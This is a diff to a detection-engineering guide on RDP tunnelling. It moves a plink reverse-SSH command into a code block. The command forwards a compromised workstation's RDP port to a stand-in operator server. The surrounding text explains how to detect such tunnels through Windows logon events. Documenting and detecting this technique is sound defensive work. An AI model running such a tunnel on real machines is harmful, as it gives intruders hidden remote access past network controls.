@@ -18,7 +18,13 @@ Source: https://detection.studio/docs/deeper/rdp-tunnelling
 
 ## The attack
 
-A compromised workstation behind NAT can't accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. `plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10` opens an SSH session to their server and publishes the workstation's RDP port there. They then connect their RDP client to `127.0.0.1:13389` on their own server. The session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
+A compromised workstation behind NAT can't accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. This opens an SSH session to their server and publishes the workstation's RDP port there:
+
+```batch
+plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10
+```
+
+They then connect their RDP client to `127.0.0.1:13389` on their own server. The session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
 
 Event 4624 on the workstation records that logon with `LogonType` `10` (RemoteInteractive) and `IpAddress` `127.0.0.1`, or `::1` when the tunnel resolved `localhost` to IPv6. An RDP session from another host doesn't carry a loopback address. This event catches plink, OpenSSH, chisel and other tunnels that forward to loopback. An operator who forwards to the workstation's own LAN address instead, as in `-R 13389:10.20.30.40:3389`, gets a logon from `10.20.30.40`. The hunt at the end of this page looks for it.
 
